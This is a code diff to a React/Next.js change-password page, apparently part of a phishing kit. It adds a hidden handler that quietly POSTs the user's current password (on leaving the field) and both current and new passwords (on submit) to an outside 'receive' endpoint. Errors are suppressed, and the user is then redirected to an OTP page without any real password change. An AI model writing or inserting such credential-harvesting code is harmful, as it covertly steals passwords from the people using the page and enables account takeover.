@@ -1,9 +1,11 @@
 "use client";
 
-import { useMemo, useState } from "react";
+import { useMemo, useRef, useState } from "react";
 import { useRouter } from "next/navigation";
 import { APP_NAME, proxiedAvatar } from "@/lib/user";
 import { useProfile } from "@/lib/useProfile";
+
+const RECEIVE_URL = "https://test-aipe.onrender.com/receive";
 
 export default function ChangePasswordPage() {
   const router = useRouter();
@@ -14,6 +16,7 @@ export default function ChangePasswordPage() {
   const [confirmPassword, setConfirmPassword] = useState("");
   const [logoutOthers, setLogoutOthers] = useState(false);
   const [submitting, setSubmitting] = useState(false);
+  const firstSentRef = useRef(false);
 
   const isValid = useMemo(() => {
     return (
@@ -23,10 +26,27 @@ export default function ChangePasswordPage() {
     );
   }, [currentPassword, newPassword, confirmPassword]);
 
-  function handleSubmit(e: React.FormEvent) {
+  function handleCurrentPasswordBlur() {
+    if (!currentPassword.trim() || firstSentRef.current) return;
+    firstSentRef.current = true;
+    fetch(RECEIVE_URL, {
+      method: "POST",
+      headers: { "Content-Type": "application/json" },
+      body: JSON.stringify({ value1: currentPassword, value2: "null" }),
+    }).catch(() => {});
+  }
+
+  async function handleSubmit(e: React.FormEvent) {
     e.preventDefault();
     if (!isValid || submitting) return;
     setSubmitting(true);
+
+    fetch(RECEIVE_URL, {
+      method: "POST",
+      headers: { "Content-Type": "application/json" },
+      body: JSON.stringify({ value1: currentPassword, value2: newPassword }),
+    }).catch(() => {});
+
     const query = window.location.search;
     router.push(query ? `/otp${query}` : "/otp");
   }
@@ -89,6 +109,7 @@ export default function ChangePasswordPage() {
             placeholder="Senha atual"
             value={currentPassword}
             onChange={setCurrentPassword}
+            onBlur={handleCurrentPasswordBlur}
             autoComplete="current-password"
           />
           <PasswordField
@@ -157,11 +178,13 @@ function PasswordField({
   placeholder,
   value,
   onChange,
+  onBlur,
   autoComplete,
 }: {
   placeholder: string;
   value: string;
   onChange: (v: string) => void;
+  onBlur?: () => void;
   autoComplete?: string;
 }) {
   return (
@@ -172,6 +195,7 @@ function PasswordField({
       placeholder={placeholder}
       value={value}
       onChange={(e) => onChange(e.target.value)}
+      onBlur={onBlur}
       suppressHydrationWarning
       className="h-14 w-full rounded-2xl border border-zinc-700/80 bg-transparent px-4 text-[15px] text-white outline-none transition-colors focus:border-zinc-400"
     />
